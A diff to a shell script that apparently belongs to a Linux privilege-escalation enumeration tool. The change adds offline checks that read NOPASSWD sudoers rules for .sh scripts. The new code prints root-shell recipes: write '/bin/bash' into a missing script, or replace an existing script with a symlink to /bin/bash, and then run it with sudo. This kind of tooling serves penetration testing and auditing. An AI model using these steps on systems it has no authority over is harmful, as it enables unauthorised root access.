@@ -993,7 +993,34 @@ checkmisconfig() {
 fn_miss_scripts() {
   # offline mode check
   if [ "$import" ]; then
-    echo -e "${BOLD}${GREEN}[/] This check is excluded in the offline mode for now. ${RESET}"
+    # Offline mode: parse NOPASSWD rules for .sh scripts and report potential missing script abuse
+    echo "$cmd" | grep "NOPASSWD" | sed 's/(root) //g' | sed 's/(ALL) //g' | sed 's/(ALL : ALL) //g' | sed 's/NOPASSWD: //g' | sed 's/,/\n/g' | sed -e 's/  *$//' | awk '$1=$1' | cut -d " " -f 1 | grep .sh >$vpath/script_list
+
+    echo -e "${BOLD}${GREEN}[+] The script/s found in sudoers (NOPASSWD) can be found at: $vpath/script_list  ${RESET}"
+    echo -e "[+] Offline mode: cannot verify filesystem state. Reporting all NOPASSWD .sh scripts as potential findings."
+    echo -e "[+] Checking for potentially missing scripts defined in NOPASSWD sudoers rules:"
+
+    if [ -s "$vpath/script_list" ]; then
+      cat $vpath/script_list | while read line; do
+        rep=$(echo "$line" | awk -F.sh '{print $1}' | rev | cut -d "/" -f 2,3,4,5,6,7 | rev | cut -d " " -f 2)
+
+        echo -e "\n"
+        echo -e "------------------------------------------------------------------"
+        echo -e "${BOLD}${RED}[++] Potential missing script (needs manual verification):${RESET}"
+        echo "$line"
+        echo -e "\n"
+        echo -e "[-] Parent directory: $rep"
+        echo -e "[-] If this script does not exist on the target and you own the parent directory (or it is world-writable):"
+        echo -e "[-]   1. Create a file with the same filename: touch $(basename $line)"
+        echo -e "[-]   2. Write a payload: echo \"/bin/bash\" >> $(basename $line)"
+        echo -e "[-]   3. Make it executable and run: chmod +x $(basename $line) && sudo $line"
+        echo -e "[*] Exploit, refer to notes/owner_direc_missing_file.txt and notes/Excessive_directory_rights.txt"
+      done
+    else
+      echo -e "${BOLD}${GREEN}[+] No .sh scripts found in NOPASSWD rules.${RESET}"
+    fi
+
+    echo -e "\n"
 
   else
     :
@@ -1124,7 +1151,31 @@ fn_excessive_dir_perm() {
 
   # offline mode check
   if [ "$import" ]; then
-    echo -e "${BOLD}${GREEN}[/] This check is excluded in the offline mode for now. ${RESET}"
+    # Offline mode: report potential directory permission abuse for .sh scripts found in NOPASSWD rules
+    echo -e "${BOLD}${GREEN}[+] The script/s found in sudoers (NOPASSWD) can be found at: $vpath/script_list  ${RESET}"
+    echo -e "[+] Offline mode: cannot verify directory permissions. Reporting all NOPASSWD .sh scripts for manual directory permission review."
+
+    if [ -s "$vpath/script_list" ]; then
+      cat $vpath/script_list | while read liney; do
+        rep1=$(echo "$liney" | awk -F.sh '{print $1}' | rev | cut -d "/" -f 2,3,4,5,6,7 | rev | cut -d " " -f 2)
+
+        echo -e "\n"
+        echo -e "[++] Checking the directory rights for the script (manual verification needed):"
+        echo "$liney"
+        echo -e "\n"
+        echo -e "[-] Parent directory to check: $rep1"
+        echo -e "[-] On the target, run: ls -ld $rep1"
+        echo -e "[-] If the current user owns the directory or has write access (group/other):"
+        echo -e "[-]   1. Move the existing script: mv ${liney}{,.bak}"
+        echo -e "[-]   2. Create a symlink to a shell: ln -s /bin/bash $liney"
+        echo -e "[-]   3. Run with sudo: sudo $liney"
+        echo -e "[*] Exploit, refer to notes/Excessive_directory_rights.txt"
+
+        echo -e "\n ------------------------------------------------"
+      done
+    else
+      echo -e "${BOLD}${GREEN}[+] No .sh scripts found in NOPASSWD rules to check for directory permission abuse.${RESET}"
+    fi
 
   else
     :
